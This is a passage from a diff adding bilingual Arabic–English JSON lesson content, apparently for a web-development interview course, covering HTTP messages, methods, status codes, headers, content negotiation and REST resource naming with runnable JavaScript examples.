+              "Lines end with `\\r\\n` (CRLF). `Content-Length` gives the body size in bytes, or `Transfer-Encoding: chunked` when the size is not known upfront."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "POST /api/orders?notify=true HTTP/1.1\nHost: shop.example.com\nContent-Type: application/json\nContent-Length: 29\nAuthorization: Bearer eyJhbGciOi...\n\n{\"productId\":42,\"quantity\":2}\n\nHTTP/1.1 201 Created\nLocation: /api/orders/981\nContent-Type: application/json\nContent-Length: 25\n\n{\"id\":981,\"status\":\"new\"}",
+            "try": {
+              "ar": "جرّب curl -v وشوف الرسالة اللي curl بيبعتها فعلاً.",
+              "en": "Run curl -v and look at the message curl actually sends."
+            }
+          },
+          "tip": {
+            "ar": "`Host` header إجباري في HTTP/1.1 — هو اللي بيخلي سيرفر واحد يستضيف مواقع كتير.",
+            "en": "The `Host` header is mandatory in HTTP/1.1 — it lets one server host many sites."
+          }
+        },
+        {
+          "heading": {
+            "ar": "نعمل parse لـ request بإيدينا",
+            "en": "Parsing a request by hand"
+          },
+          "body": {
+            "ar": [
+              "عشان تثبت الفكرة: نقسم على السطر الفاضي (`\\r\\n\\r\\n`) عشان نفصل الـ head عن الـ body، وبعدين أول سطر، وبعدين الـ headers.",
+              "أسماء الـ headers **case-insensitive**، فبنخليها lowercase. وده نفس اللي `Headers` في الـ browser بيعمله."
+            ],
+            "en": [
+              "To make it concrete: split on the empty line (`\\r\\n\\r\\n`) to separate head from body, then the start line, then the headers.",
+              "Header names are **case-insensitive**, so we lowercase them — exactly what the browser `Headers` class does."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const raw = 'GET /api/users?role=admin&page=2 HTTP/1.1\\r\\n' +\n  'Host: api.example.com\\r\\n' +\n  'Accept: application/json\\r\\n' +\n  'X-Request-Id: abc123\\r\\n\\r\\n';\n\nconst [head, body] = raw.split('\\r\\n\\r\\n');\nconst [startLine, ...headerLines] = head.split('\\r\\n');\nconst [method, target, version] = startLine.split(' ');\nconst headers = new Headers(headerLines.map(l => {\n  const i = l.indexOf(':');\n  return [l.slice(0, i).trim(), l.slice(i + 1).trim()];\n}));\nconst url = new URL(target, 'http://' + headers.get('host'));\n\nconsole.log(method, url.pathname, version);       // GET /api/users HTTP/1.1\nconsole.log(Object.fromEntries(url.searchParams)); // { role: 'admin', page: '2' }\nconsole.log(headers.get('x-request-id'));          // abc123\nconsole.log(JSON.stringify(body));                 // \"\"",
+            "try": {
+              "ar": "ضيف body و Content-Length للـ request وخليه POST.",
+              "en": "Add a body and Content-Length and make it a POST."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "Request و Response في JavaScript",
+            "en": "Request and Response in JavaScript"
+          },
+          "body": {
+            "ar": [
+              "الـ browser (و Node 18+) فيهم classes بتمثّل نفس الرسايل: `Request` و `Response` و `Headers`. ده اللي `fetch` بيستخدمه، وده اللي Next.js route handlers و Cloudflare Workers بيشتغلوا بيه.",
+              "خلي بالك: الـ body **stream** وبيتقري مرة واحدة بس (`.json()` أو `.text()`)، لو محتاجه مرتين استخدم `.clone()`."
+            ],
+            "en": [
+              "Browsers (and Node 18+) ship classes for the same messages: `Request`, `Response`, `Headers`. They are what `fetch` uses, and what Next.js route handlers and Cloudflare Workers are built on.",
+              "Careful: the body is a **stream** that can be read only once (`.json()` or `.text()`); use `.clone()` if you need it twice."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const req = new Request('https://api.example.com/orders', {\n  method: 'POST',\n  headers: { 'Content-Type': 'application/json' },\n  body: JSON.stringify({ productId: 42, quantity: 2 }),\n});\nconsole.log(req.method, new URL(req.url).pathname); // POST /orders\nconsole.log(await req.json());                       // { productId: 42, quantity: 2 }\nconsole.log(req.bodyUsed);                           // true\n\nconst res = Response.json({ id: 981 }, { status: 201, headers: { Location: '/orders/981' } });\nconsole.log(res.status, res.ok);                     // 201 true\nconsole.log(res.headers.get('content-type'));        // application/json\nconsole.log(res.headers.get('location'));            // /orders/981",
+            "try": {
+              "ar": "جرّب تقرا req.json() مرتين وشوف الـ error.",
+              "en": "Call req.json() twice and see the error."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الرسالة = start line + headers + سطر فاضي + body",
+          "السطور بتنتهي بـ CRLF",
+          "أسماء الـ headers case-insensitive",
+          "Request / Response / Headers هي نفس الرسايل في JavaScript، والـ body بيتقري مرة واحدة"
+        ],
+        "en": [
+          "Message = start line + headers + empty line + body",
+          "Lines end with CRLF",
+          "Header names are case-insensitive",
+          "Request / Response / Headers model the same messages in JS; a body can be read once"
+        ]
+      },
+      "related": [
+        "http-l09"
+      ]
+    },
+    {
+      "id": "http-c06",
+      "part": "http",
+      "level": "basics",
+      "title": {
+        "ar": "الـ Methods: safe و idempotent",
+        "en": "Methods: safe and idempotent"
+      },
+      "intro": {
+        "ar": "اختيار الـ method الصح مش شكليات: الـ caches والـ proxies والـ browsers والـ retries كلهم بيتصرفوا على أساسه.",
+        "en": "Choosing the right method is not cosmetic: caches, proxies, browsers and retry logic all behave based on it."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ methods الأساسية",
+            "en": "The main methods"
+          },
+          "body": {
+            "ar": [
+              "- `GET`: هات resource. ملوش body. بيتعمله cache.",
+              "- `POST`: اعمل حاجة جديدة أو action مش idempotent (create order, send email).",
+              "- `PUT`: استبدل الـ resource كله بالـ body اللي باعته (أو اعمله لو مش موجود عند URL معروف).",
+              "- `PATCH`: عدّل جزء من الـ resource.",
+              "- `DELETE`: امسح.",
+              "- `HEAD`: زي GET بس من غير body (تعرف الحجم أو الـ ETag). `OPTIONS`: إيه المسموح (وبيستخدمه الـ CORS preflight)."
+            ],
+            "en": [
+              "- `GET`: fetch a resource. No body. Cacheable.",
+              "- `POST`: create something or run a non-idempotent action (create order, send email).",
+              "- `PUT`: replace the whole resource with the body (or create it at a known URL).",
+              "- `PATCH`: partially update a resource.",
+              "- `DELETE`: remove it.",
+              "- `HEAD`: like GET without a body (check size or ETag). `OPTIONS`: what is allowed (used by CORS preflight)."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "Safe و Idempotent",
+            "en": "Safe and idempotent"
+          },
+          "body": {
+            "ar": [
+              "**Safe** = مبيغيرش حاجة على السيرفر (read-only): `GET` و `HEAD` و `OPTIONS`. الـ crawlers والـ prefetch بيضربوها بحرية، فأوعى تعمل `GET /delete?id=5`.",
+              "**Idempotent** = لو بعته مرة أو عشر مرات النتيجة النهائية على السيرفر واحدة: كل الـ safe methods + `PUT` + `DELETE`.",
+              "`POST` و `PATCH` **مش** idempotent بالضرورة: POST مرتين = طلبين. ده بيفرق جداً في الـ retries: الـ client يقدر يعيد PUT بأمان لو الـ network وقعت، لكن POST محتاج **idempotency key**.",
+              "خلي بالك: idempotent بيتكلم عن **الحالة على السيرفر** مش عن الـ response. `DELETE` تاني ممكن يرجع `404` بدل `204` وده عادي."
+            ],
+            "en": [
+              "**Safe** = does not change server state (read-only): `GET`, `HEAD`, `OPTIONS`. Crawlers and prefetchers hit them freely, so never build `GET /delete?id=5`.",
+              "**Idempotent** = sending it once or ten times leaves the server in the same final state: all safe methods + `PUT` + `DELETE`.",
+              "`POST` and `PATCH` are **not** necessarily idempotent: POST twice = two requests. This matters for retries: a client can safely retry a PUT after a network drop, but a POST needs an **idempotency key**.",
+              "Note: idempotency is about **server state**, not the response. A second `DELETE` may return `404` instead of `204`, and that is fine."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: retrying after a timeout\nconst db = { balance: 100, items: new Map() };\nconst handlers = {\n  'POST /deposits': (body) => { db.balance += body.amount; },\n  'PUT /items/7': (body) => { db.items.set(7, body); },\n};\nfunction sendTwice(route, body) { handlers[route](body); handlers[route](body); }\n\nsendTwice('POST /deposits', { amount: 50 });\nconsole.log(db.balance);      // 200  (charged twice!)\nsendTwice('PUT /items/7', { name: 'Mug', price: 90 });\nconsole.log(db.items.size, db.items.get(7)); // 1 { name: 'Mug', price: 90 }",
+            "try": {
+              "ar": "حوّل الـ deposit لـ PUT /deposits/:id بـ id بيبعته الـ client وشوف هيبقى idempotent إزاي.",
+              "en": "Turn the deposit into PUT /deposits/:id with a client-chosen id and see how it becomes idempotent."
+            }
+          },
+          "tip": {
+            "ar": "جدول تحفظه: GET/HEAD/OPTIONS = safe + idempotent، PUT/DELETE = idempotent، POST/PATCH = لا ده ولا ده.",
+            "en": "Table to memorise: GET/HEAD/OPTIONS = safe + idempotent; PUT/DELETE = idempotent; POST/PATCH = neither."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Methods والـ caching والـ forms",
+            "en": "Methods, caching and forms"
+          },
+          "body": {
+            "ar": [
+              "- الـ responses بتاعة `GET` و `HEAD` هي اللي بتتعمل cache افتراضياً. `POST` نادراً.",
+              "- الـ HTML forms بتعرف `GET` و `POST` بس؛ عشان كده Laravel و Rails بيعملوا method spoofing بـ `_method=PUT`.",
+              "- الـ `GET` مع body مش ممنوع بالـ spec بس معناه مش معرّف، وكتير من الـ proxies بترميه. حط الـ filters في الـ query، أو استخدم `POST /search` لو معقدة جداً (وفي method جديدة اسمها `QUERY` لسه بتتعمل standard)."
+            ],
+            "en": [
+              "- Responses to `GET` and `HEAD` are cacheable by default; `POST` rarely.",
+              "- HTML forms only know `GET` and `POST`; that is why Laravel and Rails spoof methods with `_method=PUT`.",
+              "- `GET` with a body is not forbidden but has no defined meaning, and many proxies drop it. Put filters in the query, or use `POST /search` for very complex ones (a new `QUERY` method is being standardised)."
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Safe = read-only: GET, HEAD, OPTIONS",
+          "Idempotent = نفس النتيجة لو اتكرر: + PUT و DELETE",
+          "POST و PATCH مش idempotent → محتاجين idempotency key للـ retry",
+          "أوعى تغيّر state في GET"
+        ],
+        "en": [
+          "Safe = read-only: GET, HEAD, OPTIONS",
+          "Idempotent = same result when repeated: + PUT and DELETE",
+          "POST and PATCH are not idempotent → retries need an idempotency key",
+          "Never change state in a GET"
+        ]
+      },
+      "related": [
+        "http-l04",
+        "http-l13"
+      ]
+    },
+    {
+      "id": "http-c07",
+      "part": "http",
+      "level": "basics",
+      "title": {
+        "ar": "الـ Status codes",
+        "en": "Status codes"
+      },
+      "intro": {
+        "ar": "الـ status code هو أول حاجة الـ client والـ monitoring والـ caches بيبصوا عليها. رجّع الكود الصح بدل `200` لكل حاجة.",
+        "en": "The status code is the first thing clients, monitoring and caches look at. Return the right one instead of `200` for everything."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "العائلات الخمسة",
+            "en": "The five families"
+          },
+          "body": {
+            "ar": [
+              "- `1xx` معلومات: `101 Switching Protocols` (WebSocket upgrade)، `103 Early Hints`.",
+              "- `2xx` نجاح: `200 OK`، `201 Created` (+ `Location`)، `202 Accepted` (هيتعمل بعدين في الـ background)، `204 No Content`.",
+              "- `3xx` redirect: `301` / `308` دائم، `302` / `307` مؤقت، `304 Not Modified` (استخدم الـ cache).",
+              "- `4xx` غلطة الـ client: الـ request نفسه محتاج يتغير.",
+              "- `5xx` غلطة السيرفر: الـ request ممكن يكون سليم وإعادة المحاولة ممكن تنجح."
+            ],
+            "en": [
+              "- `1xx` informational: `101 Switching Protocols` (WebSocket upgrade), `103 Early Hints`.",
+              "- `2xx` success: `200 OK`, `201 Created` (+ `Location`), `202 Accepted` (processed later in the background), `204 No Content`.",
+              "- `3xx` redirection: `301` / `308` permanent, `302` / `307` temporary, `304 Not Modified` (use your cache).",
+              "- `4xx` client error: the request itself must change.",
+              "- `5xx` server error: the request may be fine and a retry may succeed."
+            ]
+          },
+          "tip": {
+            "ar": "`307` و `308` بيحافظوا على الـ method والـ body، لكن `301` و `302` الـ browsers بتحوّل فيهم الـ POST لـ GET.",
+            "en": "`307` and `308` preserve the method and body; with `301` and `302` browsers turn a POST into a GET."
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ 4xx اللي بتتسأل عنها",
+            "en": "The 4xx codes interviewers ask about"
+          },
+          "body": {
+            "ar": [
+              "- `400 Bad Request`: الـ JSON بايظ أو الشكل غلط.",
+              "- `401 Unauthorized`: في الحقيقة معناها **unauthenticated** — مين انت؟ مفيش token أو الـ token منتهي. لازم يبقى معاها `WWW-Authenticate`.",
+              "- `403 Forbidden`: عارفين انت مين، بس **مش مسموحلك**.",
+              "- `404 Not Found`، `405 Method Not Allowed` (لازم `Allow` header)، `409 Conflict` (تعارض مع الحالة الحالية: email مستخدم، version قديمة).",
+              "- `422 Unprocessable Content`: الشكل سليم بس الـ validation فشل (Laravel بيستخدمها). `429 Too Many Requests` مع `Retry-After`."
+            ],
+            "en": [
+              "- `400 Bad Request`: malformed JSON or wrong shape.",
+              "- `401 Unauthorized`: actually means **unauthenticated** — who are you? Missing or expired token. Must include `WWW-Authenticate`.",
+              "- `403 Forbidden`: we know who you are, but you are **not allowed**.",
+              "- `404 Not Found`, `405 Method Not Allowed` (must send an `Allow` header), `409 Conflict` (clashes with current state: email taken, stale version).",
+              "- `422 Unprocessable Content`: well-formed but validation failed (Laravel uses it). `429 Too Many Requests` with `Retry-After`."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function statusFor({ user, canEdit, exists, valid }) {\n  if (!user) return 401;      // not authenticated\n  if (!exists) return 404;\n  if (!canEdit) return 403;   // authenticated, but not allowed\n  if (!valid) return 422;\n  return 200;\n}\nconsole.log(statusFor({ user: null }));                                         // 401\nconsole.log(statusFor({ user: 'mona', exists: true, canEdit: false }));         // 403\nconsole.log(statusFor({ user: 'mona', exists: true, canEdit: true, valid: false })); // 422\nconsole.log(statusFor({ user: 'mona', exists: false }));                        // 404",
+            "try": {
+              "ar": "فكّر: لو عايز تخبي وجود الـ resource عن اللي مش مسموحله، ترجّع 404 بدل 403.",
+              "en": "Think: to hide that a resource exists from unauthorised users, return 404 instead of 403."
+            }
+          },
+          "tip": {
+            "ar": "401 = \"مين انت؟\"، 403 = \"عارفك، بس لا\".",
+            "en": "401 = \"who are you?\", 403 = \"I know you, but no\"."
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ 5xx والـ retries",
+            "en": "5xx and retries"
+          },
+          "body": {
+            "ar": [
+              "- `500 Internal Server Error`: exception مش متوقع. متطلعش الـ stack trace لليوزر.",
+              "- `502 Bad Gateway`: الـ proxy/load balancer جاله رد بايظ من الـ upstream (الـ app واقع مثلاً).",
+              "- `503 Service Unavailable`: السيرفر مشغول أو في maintenance — ممكن مع `Retry-After`.",
+              "- `504 Gateway Timeout`: الـ upstream مردّش في الوقت.",
+              "الـ client يقدر يعمل retry مع **exponential backoff + jitter** على 502/503/504/429، بس على methods idempotent أو مع idempotency key."
+            ],
+            "en": [
+              "- `500 Internal Server Error`: an unexpected exception. Never leak the stack trace.",
+              "- `502 Bad Gateway`: the proxy/load balancer got an invalid response from upstream (e.g. the app crashed).",
+              "- `503 Service Unavailable`: overloaded or in maintenance — possibly with `Retry-After`.",
+              "- `504 Gateway Timeout`: upstream did not answer in time.",
+              "Clients may retry with **exponential backoff + jitter** on 502/503/504/429, but only for idempotent methods or with an idempotency key."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function backoff(attempt, baseMs = 200, capMs = 5000, rand = Math.random) {\n  const exp = Math.min(capMs, baseMs * 2 ** attempt);\n  return Math.round(rand() * exp);  // \"full jitter\"\n}\nconst fixed = () => 0.5;            // deterministic for the demo\nfor (let a = 0; a < 6; a++) console.log('attempt', a, '->', backoff(a, 200, 5000, fixed), 'ms');\n// attempt 0 -> 100 ms\n// attempt 1 -> 200 ms\n// attempt 2 -> 400 ms\n// attempt 3 -> 800 ms\n// attempt 4 -> 1600 ms\n// attempt 5 -> 2500 ms",
+            "try": {
+              "ar": "شيل الـ fixed وخليه Math.random وشغّل كذا مرة.",
+              "en": "Remove fixed, use Math.random and run it several times."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "2xx نجاح، 3xx redirect، 4xx غلطة الـ client، 5xx غلطة السيرفر",
+          "201 + Location للـ create و 204 لما مفيش body",
+          "401 = unauthenticated، 403 = forbidden",
+          "405 لازم معاه Allow و 429 معاه Retry-After",
+          "Retry بـ backoff + jitter على الـ idempotent بس"
+        ],
+        "en": [
+          "2xx success, 3xx redirect, 4xx client error, 5xx server error",
+          "201 + Location on create, 204 when there is no body",
+          "401 = unauthenticated, 403 = forbidden",
+          "405 comes with Allow, 429 with Retry-After",
+          "Retry with backoff + jitter only for idempotent requests"
+        ]
+      },
+      "related": [
+        "http-l05",
+        "http-l06",
+        "http-l07",
+        "http-l08"
+      ]
+    },
+    {
+      "id": "http-c08",
+      "part": "http",
+      "level": "basics",
+      "title": {
+        "ar": "الـ Headers والـ Content types والـ negotiation",
+        "en": "Headers, content types and negotiation"
+      },
+      "intro": {
+        "ar": "الـ headers هي الـ metadata اللي بتتحكم في كل حاجة: نوع البيانات، الـ caching، الـ auth، الـ CORS، والأمان.",
+        "en": "Headers are the metadata that control everything: data format, caching, auth, CORS and security."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "أهم الـ headers",
+            "en": "The headers that matter most"
+          },
+          "body": {
+            "ar": [
+              "**Request**: `Host`، `Accept`، `Accept-Language`، `Accept-Encoding`، `Authorization`، `Cookie`، `Content-Type`، `If-None-Match`، `Origin`، `User-Agent`.",
+              "**Response**: `Content-Type`، `Content-Length`، `Content-Encoding`، `Cache-Control`، `ETag`، `Location`، `Set-Cookie`، `Vary`، `Access-Control-Allow-*`.",
+              "الـ headers المخصصة كانت بتبدأ بـ `X-` (زي `X-Request-Id`) — ده convention قديم ومبقاش مطلوب، بس لسه شائع.",
+              "في HTTP/2 و 3 أسماء الـ headers بتتبعت lowercase، والـ `Host` بقى pseudo-header اسمه `:authority`."
+            ],
+            "en": [
+              "**Request**: `Host`, `Accept`, `Accept-Language`, `Accept-Encoding`, `Authorization`, `Cookie`, `Content-Type`, `If-None-Match`, `Origin`, `User-Agent`.",
+              "**Response**: `Content-Type`, `Content-Length`, `Content-Encoding`, `Cache-Control`, `ETag`, `Location`, `Set-Cookie`, `Vary`, `Access-Control-Allow-*`.",
+              "Custom headers used to start with `X-` (like `X-Request-Id`) — an old convention, no longer required but still common.",
+              "In HTTP/2 and 3 header names are sent lowercase, and `Host` becomes the `:authority` pseudo-header."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const h = new Headers();\nh.set('Content-Type', 'application/json');\nh.append('Accept', 'text/html');\nh.append('Accept', 'application/json');\nconsole.log(h.get('content-type')); // application/json\nconsole.log(h.get('ACCEPT'));       // text/html, application/json\nconsole.log(h.has('authorization')); // false\nconsole.log([...h.keys()]);         // [ 'accept', 'content-type' ]",
+            "try": {
+              "ar": "جرّب h.append لـ Set-Cookie مرتين وبعدين h.getSetCookie().",
+              "en": "Append Set-Cookie twice and call h.getSetCookie()."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ Content-Type و الـ MIME types",
+            "en": "Content-Type and MIME types"
+          },
+          "body": {
+            "ar": [
+              "الـ `Content-Type` بيقول الـ body ده إيه: `type/subtype` + parameters اختيارية زي `charset`.",
+              "- `application/json`، `text/html; charset=utf-8`، `text/plain`.",
+              "- `application/x-www-form-urlencoded`: الـ form العادي (`a=1&b=2`).",
+              "- `multipart/form-data; boundary=...`: الـ form اللي فيه files. متكتبش الـ header ده بإيدك مع `FormData`، الـ browser هو اللي بيحط الـ boundary.",
+              "- `application/problem+json`: format الأخطاء الـ standard (هنشوفه في API design).",
+              "السيرفر لازم يبعت Content-Type صح، ومعاه `X-Content-Type-Options: nosniff` عشان الـ browser ميخمّنش النوع."
+            ],
+            "en": [
+              "`Content-Type` says what the body is: `type/subtype` plus optional parameters such as `charset`.",
+              "- `application/json`, `text/html; charset=utf-8`, `text/plain`.",
+              "- `application/x-www-form-urlencoded`: a classic form (`a=1&b=2`).",
+              "- `multipart/form-data; boundary=...`: a form with files. Do not set this header yourself with `FormData`; the browser adds the boundary.",
+              "- `application/problem+json`: the standard error format (see API design).",
+              "Servers must send the right Content-Type, together with `X-Content-Type-Options: nosniff` so the browser does not guess."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function parseContentType(value) {\n  const [type, ...params] = value.split(';').map(s => s.trim());\n  const out = { type: type.toLowerCase(), params: {} };\n  for (const p of params) {\n    const [k, v] = p.split('=');\n    out.params[k.toLowerCase()] = v.replace(/^\"|\"$/g, '');\n  }\n  return out;\n}\nconsole.log(parseContentType('text/html; charset=UTF-8'));\n// { type: 'text/html', params: { charset: 'UTF-8' } }\nconsole.log(parseContentType('multipart/form-data; boundary=\"----abc\"').params.boundary); // ----abc\nconst isJson = ct => /^application\\/([\\w.-]+\\+)?json$/.test(parseContentType(ct).type);\nconsole.log(isJson('application/problem+json'), isJson('text/json')); // true false",
+            "try": {
+              "ar": "ضيف application/vnd.api+json وشوف الـ isJson.",
+              "en": "Try application/vnd.api+json with isJson."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "Content negotiation",
+            "en": "Content negotiation"
+          },
+          "body": {
+            "ar": [
+              "الـ client بيقول هو يفضّل إيه في `Accept` و `Accept-Language` و `Accept-Encoding`، مع **q-values** (أولوية من 0 لـ 1، الافتراضي 1).",
+              "السيرفر يختار أحسن حاجة عنده ويرجعها، أو `406 Not Acceptable` لو مفيش حاجة مناسبة (معظم الـ APIs بترجع JSON وخلاص).",
+              "لو الـ response بيختلف حسب header معين، لازم السيرفر يبعت `Vary: Accept-Language` مثلاً، عشان الـ caches متخلطش النسخ."
+            ],
+            "en": [
+              "The client states its preferences in `Accept`, `Accept-Language`, `Accept-Encoding`, with **q-values** (priority 0–1, default 1).",
+              "The server picks the best representation it has, or returns `406 Not Acceptable` if none fits (most APIs just return JSON).",
+              "If the response varies by a header, the server must send e.g. `Vary: Accept-Language` so caches do not mix versions."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function negotiate(acceptHeader, available) {\n  const prefs = acceptHeader.split(',').map(part => {\n    const [range, ...params] = part.trim().split(';');\n    const q = params.map(p => p.trim()).find(p => p.startsWith('q='));\n    return { range: range.trim(), q: q ? Number(q.slice(2)) : 1 };\n  }).filter(p => p.q > 0).sort((a, b) => b.q - a.q);\n\n  for (const { range } of prefs) {\n    const [t, s] = range.split('/');\n    const hit = available.find(a => {\n      const [at, as] = a.split('/');\n      return (t === '*' || t === at) && (s === '*' || s === as);\n    });\n    if (hit) return hit;\n  }\n  return null; // -> 406 Not Acceptable\n}\nconsole.log(negotiate('text/html;q=0.8, application/json', ['text/html', 'application/json'])); // application/json\nconsole.log(negotiate('image/*', ['text/html', 'image/webp']));      // image/webp\nconsole.log(negotiate('application/xml', ['application/json']));     // null",
+            "try": {
+              "ar": "جرّب \"*/*;q=0.1, text/csv\" مع available فيها text/csv.",
+              "en": "Try \"*/*;q=0.1, text/csv\" with text/csv available."
+            }
+          },
+          "tip": {
+            "ar": "الـ browsers بتبعت `Accept-Language: ar-EG,ar;q=0.9,en;q=0.8` — استخدمه كـ default للغة الموقع.",
+            "en": "Browsers send `Accept-Language: ar-EG,ar;q=0.9,en;q=0.8` — use it as the default site language."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ headers هي الـ metadata: نوع، cache، auth، أمان",
+          "Content-Type = type/subtype + params زي charset",
+          "مع FormData متحطش Content-Type بإيدك",
+          "Accept + q-values = content negotiation، و 406 لو مفيش match",
+          "Vary بيقول للـ cache الـ response بيختلف حسب إيه"
+        ],
+        "en": [
+          "Headers are the metadata: type, caching, auth, security",
+          "Content-Type = type/subtype + params such as charset",
+          "Never set Content-Type yourself with FormData",
+          "Accept + q-values = content negotiation; 406 when nothing matches",
+          "Vary tells caches which headers change the response"
+        ]
+      },
+      "related": [
+        "http-l09"
+      ]
+    },
+    {
+      "id": "http-c09",
+      "part": "api",
+      "level": "basics",
+      "title": {
+        "ar": "مبادئ REST وتسمية الـ resources",
+        "en": "REST principles and resource naming"
+      },
+      "intro": {
+        "ar": "أغلب الـ APIs اللي هتشتغل عليها REST أو قريبة منه. الـ interviewer عايز يشوف إنك بتصمم URLs و methods منطقية ومتسقة.",
+        "en": "Most APIs you will build are REST or close to it. Interviewers want to see consistent, logical URLs and methods."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "يعني إيه REST؟",
+            "en": "What REST really means"
+          },
+          "body": {
+            "ar": [
+              "REST أسلوب معماري مش protocol. أهم قيوده:",
+              "- **Resources** ليها URLs، والـ client بيتعامل مع **representations** (JSON مثلاً).",
+              "- **Uniform interface**: نفس الـ HTTP methods بنفس المعنى لكل resource.",
+              "- **Stateless**: كل request فيه كل اللي السيرفر محتاجه (token مثلاً)؛ السيرفر مبيفتكرش \"الخطوة اللي فاتت\". ده اللي بيخلي الـ horizontal scaling سهل.",
+              "- **Cacheable**: الـ responses بتقول هل ينفع يتعملها cache.",
+              "- **Layered**: ممكن يبقى في CDN و gateway في النص من غير ما الـ client يعرف."
+            ],
+            "en": [
+              "REST is an architectural style, not a protocol. Its key constraints:",
+              "- **Resources** have URLs, and clients exchange **representations** (e.g. JSON).",
+              "- **Uniform interface**: the same HTTP methods mean the same thing for every resource.",
+              "- **Stateless**: every request carries everything the server needs (e.g. a token); the server does not remember \"the previous step\". This makes horizontal scaling easy.",
+              "- **Cacheable**: responses declare whether they can be cached.",
+              "- **Layered**: CDNs and gateways can sit in between without the client knowing."
+            ]
+          },
+          "tip": {
+            "ar": "HATEOAS (links جوه الـ response) جزء من REST الأصلي بس قليل اللي بيطبقه — قولها كده في الـ interview.",
+            "en": "HATEOAS (links inside responses) is part of original REST but rarely implemented — say exactly that in an interview."
+          }
+        },
+        {
+          "heading": {
+            "ar": "تسمية الـ resources",
+            "en": "Naming resources"
+          },
+          "body": {
+            "ar": [
+              "- استخدم **أسماء جمع** مش أفعال: `/orders` مش `/getOrders`. الفعل هو الـ method.",
+              "- الـ item بالـ id: `/orders/981`. العلاقات: `/users/7/orders` (متعمقش أكتر من مستويين).",
+              "- lowercase و kebab-case: `/order-items`. ومن غير امتدادات (`.json`).",
+              "- الـ actions اللي مش CRUD: إما sub-resource (`POST /orders/981/cancellation`) أو action واضح (`POST /orders/981/cancel`). الاتنين مقبولين لو متسقين."
+            ],
+            "en": [
+              "- Use **plural nouns**, not verbs: `/orders`, not `/getOrders`. The method is the verb.",
+              "- An item by id: `/orders/981`. Relations: `/users/7/orders` (do not nest more than two levels).",
+              "- Lowercase, kebab-case: `/order-items`. No extensions (`.json`).",
+              "- Non-CRUD actions: either a sub-resource (`POST /orders/981/cancellation`) or a clear action (`POST /orders/981/cancel`). Both are fine if consistent."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "GET    /orders              # list (with ?status=paid&page=2)\nPOST   /orders              # create -> 201 + Location: /orders/981\nGET    /orders/981          # read one\nPATCH  /orders/981          # partial update\nPUT    /orders/981          # full replace\nDELETE /orders/981          # delete -> 204\nGET    /users/7/orders      # orders of one user\nPOST   /orders/981/cancel   # action that is not plain CRUD\n\n# Avoid\nGET  /getAllOrders\nPOST /orders/delete/981\nGET  /order?id=981"
+          }
+        },
+        {
+          "heading": {
+            "ar": "Router صغير: path params و 404 مقابل 405",
+            "en": "A tiny router: path params, 404 vs 405"
+          },
+          "body": {
+            "ar": [
+              "كل framework (Express و Laravel و Next) بيعمل matching للـ method + path pattern. فيه فرق مهم:",
+              "- الـ path مش موجود خالص → `404 Not Found`.",
+              "- الـ path موجود بس الـ method مش مدعوم → `405 Method Not Allowed` مع header `Allow` فيه الـ methods المتاحة."
+            ],
+            "en": [
+              "Every framework (Express, Laravel, Next) matches method + path pattern. One important distinction:",
+              "- The path does not exist at all → `404 Not Found`.",
+              "- The path exists but not with this method → `405 Method Not Allowed` with an `Allow` header listing valid methods."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const routes = [\n  ['GET', '/orders'], ['POST', '/orders'],\n  ['GET', '/orders/:id'], ['DELETE', '/orders/:id'],\n];\nfunction match(pattern, path) {\n  const p = pattern.split('/'), s = path.split('/');\n  if (p.length !== s.length) return null;\n  const params = {};\n  for (let i = 0; i < p.length; i++) {\n    if (p[i].startsWith(':')) params[p[i].slice(1)] = decodeURIComponent(s[i]);\n    else if (p[i] !== s[i]) return null;\n  }\n  return params;\n}\nfunction route(method, path) {\n  const hits = routes.filter(([, pat]) => match(pat, path));\n  if (!hits.length) return { status: 404 };\n  const hit = hits.find(([m]) => m === method);\n  if (!hit) return { status: 405, allow: hits.map(([m]) => m).join(', ') };\n  return { status: 200, params: match(hit[1], path) };\n}\nconsole.log(route('GET', '/orders/981'));  // { status: 200, params: { id: '981' } }\nconsole.log(route('PUT', '/orders/981'));  // { status: 405, allow: 'GET, DELETE' }\nconsole.log(route('GET', '/products'));    // { status: 404 }",
+            "try": {
+              "ar": "ضيف route لـ PATCH /orders/:id وشوف الـ Allow اتغير.",
+              "en": "Add PATCH /orders/:id and watch Allow change."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "REST = resources + uniform interface + stateless + cacheable",
+          "أسماء جمع والـ method هو الفعل",
+          "متعمقش في الـ nesting أكتر من مستويين",
+          "404 للـ path اللي مش موجود، 405 + Allow للـ method الغلط"
+        ],
+        "en": [
+          "REST = resources + uniform interface + stateless + cacheable",
+          "Plural nouns; the method is the verb",
+          "Do not nest deeper than two levels",
+          "404 for an unknown path, 405 + Allow for a wrong method"
+        ]
+      },
+      "related": [
+        "http-l10"
